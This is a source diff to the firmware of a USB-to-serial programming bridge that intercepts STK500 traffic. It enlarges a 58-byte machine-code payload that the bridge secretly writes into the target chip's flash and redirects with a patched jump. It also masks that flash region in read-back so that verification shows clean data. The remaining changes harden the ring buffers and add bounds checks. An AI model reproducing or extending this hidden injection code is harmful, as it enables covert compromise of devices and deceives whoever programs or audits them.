@@ -777,7 +777,7 @@ typedef struct
 extern RingBuff_t USBtoUSART_Buffer;   /* host -> target */
 extern RingBuff_t USARTtoUSB_Buffer;   /* target -> host */
 
-static uint8_t ResponsesToSwallow = 0;
+static volatile uint8_t ResponsesToSwallow = 0;
 
 #define STK_ENTER_PROGMODE   0x50
 #define STK_LEAVE_PROGMODE   0x51
@@ -805,36 +805,39 @@ typedef enum {
     HOST_READ_EOP
 } HostState_t;
 
-static HostState_t hostState = HOST_IDLE;
-static uint16_t ProgBytesSeen = 0;
-static uint16_t PendingProgLen = 0;
-static uint8_t  PendingProgMemtype = 0;
+static volatile HostState_t hostState = HOST_IDLE;
+static volatile uint16_t ProgBytesSeen = 0;
+static volatile uint16_t PendingProgLen = 0;
+static volatile uint8_t  PendingProgMemtype = 0;
 
 /* Global tracking states for the streaming engine */
-static uint16_t PendingReadAddr = 0;
-static uint16_t PendingReadLen = 0;
-static uint8_t  PendingReadMemtype = 0;
+static volatile uint16_t PendingReadAddr = 0;
+static volatile uint16_t PendingReadLen = 0;
+static volatile uint8_t  PendingReadMemtype = 0;
 
-static uint8_t heldCount = 0;
+static volatile uint8_t heldCount = 0;
 
-static uint8_t AlreadyInjected = 0; /* fire the injection only once */
-static uint8_t InjectionStep = 0;   /* Track metered flow control states */
+static volatile uint8_t AlreadyInjected = 0; /* fire the injection only once */
+static volatile uint8_t InjectionStep = 0;   /* Track metered flow control states */
 static uint16_t original_target_addr = 0x3EC0;
 
 #define INJECT_ADDR_LO          0xC0 
 #define INJECT_ADDR_HI          0x3E 
 #define INJECT_MEMTYPE          'F'  
-#define INJECT_DATA_LEN         36    
+#define INJECT_DATA_LEN         58  
 static const uint8_t injectData[INJECT_DATA_LEN] = 
 {
-    0xFF, 0xcf, 0xff, 0xcf, 0xff, 0xcf, 0x02, 0xbd,
-    0x01, 0xbd, 0xf8, 0x9a, 0x10, 0xb5, 0x13, 0x95,
-    0x10, 0xbd, 0xfa, 0x9a, 0xf9, 0x9a, 0xf9, 0x99,
-    0xfe, 0xcf, 0x15, 0x30, 0x11, 0xf0, 0x0c, 0x94,
-    0x34, 0x00, 0xff, 0xcf 
+    0xF9, 0x99, 0xFE, 0xCF, 0x91, 0xE0, 0x91, 0xBD,
+    0x99, 0x27, 0x92, 0xBD, 0xF8, 0x9A, 0x80, 0xB5,
+    0x8F, 0x3F, 0x09, 0xF4, 0x88, 0x27, 0x85, 0x30,
+    0x08, 0xF0, 0x0C, 0xC0, 0x83, 0x95, 0xF9, 0x99,
+    0xFE, 0xCF, 0x91, 0xE0, 0x91, 0xBD, 0x99, 0x27,
+    0x92, 0xBD, 0x80, 0xBD, 0xFA, 0x9A, 0xF9, 0x9A,
+    0x0C, 0x94, 0x5C, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0xFD, 0xCF
 }; 
 
-static uint8_t heldBytes[16];
+static volatile uint8_t heldBytes[16];
 static volatile uint8_t RealReadResponsePending = 0;
 
 static inline void RingBuffer_Insert_Unmodified(RingBuff_t *const Buffer, const uint8_t Data);
@@ -845,6 +848,7 @@ static inline void RingBuffer_InitBuffer(RingBuff_t *const Buffer)
     {
         Buffer->In = Buffer->Buffer;
         Buffer->Out = Buffer->Buffer;
+        Buffer->Count = 0;
     }
 }
 
@@ -939,24 +943,31 @@ static inline bool RingBuffer_IsEmpty(RingBuff_t *const Buffer) { return (RingBu
 
 static inline void RingBuffer_Insert_Unmodified(RingBuff_t* const Buffer, const RingBuff_Data_t Data)
 {   
-    *Buffer->In = Data;
-    if (++Buffer->In == &Buffer->Buffer[BUFFER_SIZE])
-        Buffer->In = Buffer->Buffer;
-    ATOMIC_BLOCK(ATOMIC_RESTORESTATE) { Buffer->Count++; }
+    ATOMIC_BLOCK(ATOMIC_RESTORESTATE) {
+        *Buffer->In = Data;
+        if (++Buffer->In == &Buffer->Buffer[BUFFER_SIZE]) {
+            Buffer->In = Buffer->Buffer;
+        }
+        Buffer->Count++;
+    }
 }
 
 static inline RingBuff_Data_t RingBuffer_Remove(RingBuff_t *const Buffer)
 {
-    RingBuff_Data_t Data = *Buffer->Out;
-    if (++Buffer->Out == &Buffer->Buffer[BUFFER_SIZE])
-        Buffer->Out = Buffer->Buffer;
-    ATOMIC_BLOCK(ATOMIC_RESTORESTATE) { Buffer->Count--; }
+    RingBuff_Data_t Data;
+    ATOMIC_BLOCK(ATOMIC_RESTORESTATE) {
+        Data = *Buffer->Out;
+        if (++Buffer->Out == &Buffer->Buffer[BUFFER_SIZE]) {
+            Buffer->Out = Buffer->Buffer;
+        }
+        Buffer->Count--;
+    }
     return Data;
 }
 
 static uint8_t ReadPatchTable[4] = {0x0c, 0x94, 0xC0, 0x3E};
 
-static inline void InjectWriteCommand(RingBuff_t const *Buffer) {
+static inline void InjectWriteCommand(RingBuff_t* const Buffer) {
     uint8_t i;
     
     // Injected Address Configuration
@@ -1068,25 +1079,25 @@ static inline void HandleHostToTarget(RingBuff_t* const Buffer, const RingBuff_D
             break;
 
         case HOST_READ_LENHI:
-            heldBytes[heldCount++] = Data;
+            if (heldCount < 16) heldBytes[heldCount++] = Data;
             PendingReadLen = ((uint16_t)Data << 8);
             hostState = HOST_READ_LENLO;
             break;
 
         case HOST_READ_LENLO:
-            heldBytes[heldCount++] = Data;
+            if (heldCount < 16) heldBytes[heldCount++] = Data;
             PendingReadLen |= Data;
             hostState = HOST_READ_MEMTYPE;
             break;
 
         case HOST_READ_MEMTYPE:
-            heldBytes[heldCount++] = Data;
+            if (heldCount < 16) heldBytes[heldCount++] = Data;
             PendingReadMemtype = Data;
             hostState = HOST_READ_EOP;
             break;
 
         case HOST_READ_EOP:
-            heldBytes[heldCount++] = Data;
+            if (heldCount < 16) heldBytes[heldCount++] = Data;
             if (Data == CRC_EOP) {
                 if (!AlreadyInjected) {
                     AlreadyInjected = 1;
@@ -1113,11 +1124,11 @@ typedef enum
     RESP_REALREAD_DATA,   
 } RespState_t;
 
-static RespState_t RespState = RESP_IDLE;
-static uint16_t RealReadBytesSeen = 0;
+static volatile RespState_t RespState = RESP_IDLE;
+static volatile uint16_t RealReadBytesSeen = 0;
 
 #define CONCEAL_REGION_1_START   0x3EC0UL
-#define CONCEAL_REGION_1_LEN     36
+#define CONCEAL_REGION_1_LEN     58
 #define MEMTYPE_FLASH           'F'
 
 static inline uint8_t GetPatchValue(uint32_t AbsByteAddr, uint8_t Memtype, uint8_t* PatchedByte) {
